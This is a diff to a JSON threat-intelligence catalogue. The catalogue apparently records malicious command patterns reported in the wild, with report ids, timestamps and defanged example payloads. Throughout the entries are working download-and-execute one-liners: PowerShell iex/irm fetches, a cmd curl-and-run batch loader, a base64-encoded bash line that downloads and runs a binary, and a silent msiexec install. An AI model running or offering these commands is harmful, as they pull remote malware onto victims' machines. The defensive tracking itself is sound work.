@@ -488,20 +488,6 @@
     ]
   },
   {
-    "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-01T14:29:51.895000+00:00",
-    "LastSeen": "2026-12-01T21:16:31.831000+00:00",
-    "ReportIds": [
-      "cmx4smydw00yt0omlfwugifr2",
-      "cmx575xg605ir0omlozk141or"
-    ],
-    "PayloadExamples": [
-      "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -762,19 +748,6 @@
     ]
   },
   {
-    "Pattern": "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url <URL>)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T14:16:12.313000+00:00",
-    "LastSeen": "2026-12-01T14:16:12.313000+00:00",
-    "ReportIds": [
-      "cmx4s5dyw00xg0omlzqui04mw"
-    ],
-    "PayloadExamples": [
-      "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url https://cdnbox7258[.]com/ue/c/QeccJplA)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat"
-    ]
-  },
-  {
     "Pattern": "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -850,6 +823,19 @@
     ],
     "PayloadExamples": [
       "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content"
+    ]
+  },
+  {
+    "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T21:16:31.831000+00:00",
+    "LastSeen": "2026-12-01T21:16:31.831000+00:00",
+    "ReportIds": [
+      "cmx575xg605ir0omlozk141or"
+    ],
+    "PayloadExamples": [
+      "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   }
 ]
